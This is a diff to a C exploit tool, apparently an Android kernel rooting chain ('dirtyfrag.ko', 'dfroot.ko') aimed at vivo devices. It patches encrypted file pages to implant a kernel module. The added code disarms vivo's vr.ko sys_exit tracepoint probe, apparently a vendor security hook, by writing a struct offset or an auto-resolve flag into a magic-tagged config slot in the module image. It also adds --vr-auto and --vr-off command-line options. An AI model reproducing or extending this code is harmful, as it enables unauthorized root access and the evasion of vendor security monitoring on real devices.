@@ -37,6 +37,15 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
+
+/* W1c: disarm vivo vr.ko's sys_exit tracepoint probe.
+ * With g_vr_auto=1, dfroot.ko reads /sys/kernel/btf/vmlinux itself and derives
+ * offsetof(struct tracepoint, funcs) — 0x48 on vivo, 0x40 on mainline — and
+ * aborts the root chain instead of guessing if resolution fails. g_vr_off is
+ * the manual fallback for supplying an offset directly. */
+static unsigned long long g_vr_off;
+static int                g_vr_auto;
+
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
@@ -395,6 +404,31 @@ static int patch_ko(void) {
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
     printf("* patch #2 (%s <- dirtyfrag.ko, %zu bytes)\n", libcxx_ko_target, len);
+    /* W1c config: locate the DF_VR_MAGIC slot in the ko image and write the
+     * offset / auto flag into the df_vr_cfg[1] / df_vr_cfg[2] that follow it.
+     * The magic lives in a volatile global array, so its image-relative offset
+     * is independent of the load address — searching by content is stable. */
+    if (g_vr_off || g_vr_auto) {
+        static const unsigned char magic[8] =
+            { 0x16, 0xFF, 0xC0, 0xDF, 0x16, 0xFF, 0xC0, 0xDF };
+        int found = 0;
+        for (size_t i = 0; i + 24 <= len; i++) {
+            if (memcmp(buf + i, magic, 8) != 0) continue;
+            unsigned long long v = g_vr_auto ? 0 : g_vr_off;
+            unsigned long long m = g_vr_auto ? 1 : 0;
+            memcpy(buf + i + 8, &v, 8);   /* cfg[1]: funcs offset */
+            memcpy(buf + i + 16, &m, 8);  /* cfg[2]: auto mode */
+            printf("* vr: cfg patched (%s)\n",
+                   g_vr_auto ? "auto-resolve" : "funcs offset provided");
+            found = 1;
+            break;
+        }
+        if (!found) {
+            printf("* vr: WARNING - ko has no vr config slot, W1c skipped\n");
+            g_vr_auto = 0;
+            g_vr_off  = 0;
+        }
+    }
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
     free(buf);
     if (ret) printf("* %s patch failed: %d\n", libcxx_ko_target, ret);
@@ -513,7 +547,8 @@ static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
 
 static void usage(const char *argv0) {
     fprintf(stderr,
-            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX\n",
+            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX"
+            " [--vr-auto | --vr-off N]\n",
             argv0);
 }
 
@@ -533,6 +568,10 @@ static int setup(int argc, char **argv) {
             spi = (uint32_t)strtoul(argv[++i], NULL, 0);
         else if (!strcmp(a, "--aes-key") && i + 1 < argc)
             have_aes = hex_to_bytes(argv[++i], aes_key, sizeof(aes_key)) == 0;
+        else if (!strcmp(a, "--vr-auto"))
+            g_vr_auto = 1;
+        else if (!strcmp(a, "--vr-off") && i + 1 < argc)
+            g_vr_off = strtoull(argv[++i], NULL, 0);
         else { usage(argv[0]); return 2; }
     }
     if (!encap_port || !sender_port || !spi || !have_aes) {
